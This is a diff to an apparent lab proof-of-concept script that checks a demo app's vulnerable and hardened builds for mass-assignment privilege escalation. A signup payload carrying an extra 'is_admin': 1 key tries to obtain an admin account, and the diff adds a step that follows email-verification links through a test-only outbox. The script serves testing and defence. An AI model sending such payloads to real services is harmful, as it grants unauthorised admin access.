@@ -35,6 +35,16 @@ def register(payload):
     return requests.post(f"{BASE}/register", json=payload)
 
 
+def complete_verification(email):
+    """If the target uses email verification (hardened build), finish it the
+    way a real user would: read our OWN inbox and follow the link. The
+    vulnerable build has no verification step, so this does nothing there.
+    Needs HARNESS_EXPOSE_TOKENS=1 on the hardened build to see the token."""
+    mail = (requests.get(f"{BASE}/outbox").json() or {}).get(email) or {}
+    if mail.get("kind") == "verify" and mail.get("token"):
+        requests.post(f"{BASE}/verify-email", json={"token": mail["token"]})
+
+
 def login(email, password):
     return requests.post(f"{BASE}/login", json={"email": email, "password": password})
 
@@ -46,7 +56,7 @@ def main():
     print("=" * 68)
 
     # --- Control: an honest registration, no privilege fields -------------
-    honest = {"username": "honest_user", "email": "honest@demo.example", "password": "pw1"}
+    honest = {"username": "honest_user", "email": "honest@demo.example", "password": "honest-password-123"}
     r = register(honest)
     print(f"\n[*] Honest signup   -> HTTP {r.status_code}: {r.text.strip()}")
 
@@ -54,12 +64,16 @@ def main():
     evil = {
         "username": "mallory",
         "email": "mallory@evil.example",
-        "password": "pw2",
+        "password": "mallory-password-456",
         "is_admin": 1,          # <-- the whole attack is this one extra key
     }
     r = register(evil)
     print(f"[*] Malicious signup-> HTTP {r.status_code}: {r.text.strip()}")
     print("    (payload carried \"is_admin\": 1)")
+
+    # Hardened build: accounts are live only after email verification.
+    complete_verification(honest["email"])
+    complete_verification(evil["email"])
 
     # --- Read back what the server actually granted -----------------------
     lh = login(honest["email"], honest["password"]).json()
@@ -74,8 +88,13 @@ def main():
         print("[+] ATTACKER GAIN - unauthenticated signup produced an ADMIN account.")
         print("    The honest account is a normal user; only the payload differed.")
         print("    Privilege escalation with zero prior access. (CWE-915)")
+    elif lm.get("is_admin") is False:
+        print("[-] Escalation did NOT occur - mallory logged in as a normal user;")
+        print("    the is_admin key was ignored.")
     else:
-        print("[-] Escalation did NOT occur - target does not appear vulnerable.")
+        print("[?] Could not log in as mallory, so the privilege check never ran.")
+        print("    Against the hardened build, run it with HARNESS_EXPOSE_TOKENS=1 so")
+        print("    the verification link can be followed.")
     print("-" * 68)
 
 
